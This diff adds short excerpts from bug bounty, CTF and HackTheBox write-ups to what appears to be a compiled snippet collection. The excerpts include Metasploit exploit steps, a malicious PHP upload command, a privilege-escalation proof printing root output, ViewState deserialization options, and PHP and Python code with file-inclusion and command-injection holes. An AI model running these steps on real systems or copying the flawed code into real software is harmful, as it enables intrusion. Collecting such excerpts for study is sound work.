@@ -1454,3 +1454,173 @@ class Product {
     }
 }
 ```
+
+## 89. ️ How I Earned a $600 Bug Bounty with Metasploit (Beginner-Friendly Case Study)
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+msfconsole
+use exploit/multi/http/medialib_deserialization
+set RHOSTS 192.168.1.105
+set RPORT 80
+check
+```
+
+## 90. ️ How I Earned a $600 Bug Bounty with Metasploit (Beginner-Friendly Case Study)
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+set PAYLOAD cmd/unix/custom
+set CMD "echo SAFE_PROOF_123"
+run
+```
+
+## 91. ️ How I Earned a $600 Bug Bounty with Metasploit (Beginner-Friendly Case Study)
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+[*] Exploit completed
+SAFE_PROOF_123
+```
+
+## 92. ️ How I Earned a $600 Bug Bounty with Metasploit (Beginner-Friendly Case Study)
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST /medialib/upload HTTP/1.1
+Host: store.example.com
+Content-Type: application/x-www-form-urlencoded
+```
+
+## 93. How to Earn $50k Finding Critical Vulnerabilities in Bug Bounty
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+# Example of a command that might be used in an RCE exploit
+curl -X POST http://vulnerable-site.com/upload -F "file=@malicious.php"
+```
+
+## 94. How to Earn $100k as a Bug Bounty Hunter
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+# Simple subdomain enumeration script
+import requests
+import sys
+def enumerate_subdomains(domain):
+    with open('wordlist.txt', 'r') as f:
+        for line in f:
+            subdomain = f"{line.strip()}.{domain}"
+            try:
+                requests.get(f"https://{subdomain}", timeout=2)
+                print(f"Found: {subdomain}")
+            except:
+                pass
+```
+
+## 95. Bug Bounty Hunting
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+import os
+def download(url):
+    os.system("wget -O- {}".format(url))
+```
+
+## 96. Bug Bounty Hunting
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+<?php
+$file = $_GET["page"];
+include $file;
+?>
+```
+
+## 97. Bug Bounty Hunting
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+<?php
+$file = $_GET["page"];
+include "lang/".$file;
+?>
+```
+
+## 98. CVE-2019–6238
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+mkdir test_dir
+cd test_dir
+mv ../Hello.c Hello.c
+clang Hello.c -o Hello
+mv Hello /usr/local/bin/Hello
+ln -s /usr/local/bin folder
+xar -c -v -f poc.xar folder folder/Hello
+```
+
+## 99. Threat Hunting for Network Based Attacks - LetsDefend [Part 2]
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+CVE : CVE-2020-1350
+Detection time : Aug 19, 2024 @ 17:28:39.956
+Signature : ET EXPLOIT Microsoft Windows DNS Server SIG Record Parsing RCE Attempt
+```
+
+## 100. Pandora | HackTheBox | OSCP Preparation
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+☐ web fuzzing server (IIS, Apache, nginx) 
+☐ dirsearch (.git) 
+☐ applications listed in the .git dump ? check for public exploits 
+☐ Do file bruteforcing on web server on starting directory / and on on every new found directory 
+☐ Check /robots.txt, /sitemap.xml, /sitemap
+☐ Enumerate shares - use EVERY TOOL
+☐ Do proper fingerprinting with -sV -sC, nmap vuln scan, wappalyzer, check CMS, check server headers, nc -nvv, check every TCP port etc
+☐ Check for public exploits on exploitDB and google
+☐ Manually inspect all traffic for site in Burp for web vulns, weird endpoints 
+☐ Rescan if you're stuck, verify tools are working properly and you're running them properly
+☐ Check UDP ports
+```
+
+## 101. Pandora | HackTheBox | OSCP Preparation
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+daniel@pandora:/tmp$ python3 CVE-2021-4034.py
+[+] Creating shared library for exploit code.
+[+] Calling execve()
+# id
+uid=0(root) gid=1001(daniel) groups=1001(daniel)
+```
+
+## 102. POV HTB Writeup
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+-p = The plugin to be used. - ViewState (Generates a ViewState using known MachineKey parameters)
+-g = gadget chain - TextFormattingRunProperties (This normally generates the shortest payload)
+-c - commands to execute
+--path = path file vuln to desrialization - /portfolio/contact.aspx
+--apppath = /
+--decryptionalg = machineKey description from the webconfig
+--decryptionkey = decryption key from the webconfig
+--validationalg = validation from the webconfig
+--validationkey = validationkey from the webconfig
+```
+
+## 103. Afrog explained for bug bounty hunters
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+figaro@pop-os ~/D/t/afrog (main)> go run /home/figaro/Desktop/tmp/afrog/cmd/afrog/main.go -t https://example.pl
+[INF] The reverse connection platform is not configured, which may affect the validation of certain RCE PoCs
+[INF] go to `/home/figaro/.config/afrog/afrog-config.yaml` to configure the reverse connection platform
+| A F R O G > 2.5.1 - 0.2.05
+001 05-25 23:22:45 wordpress-login INFO https://example.pl/wp-login.php
+002 05-25 23:22:51 CVE-2017-5487 MEDIUM https://example.pl/wp-json/wp/v2/users/
+100% (894/894), 4m0s⏎
+```
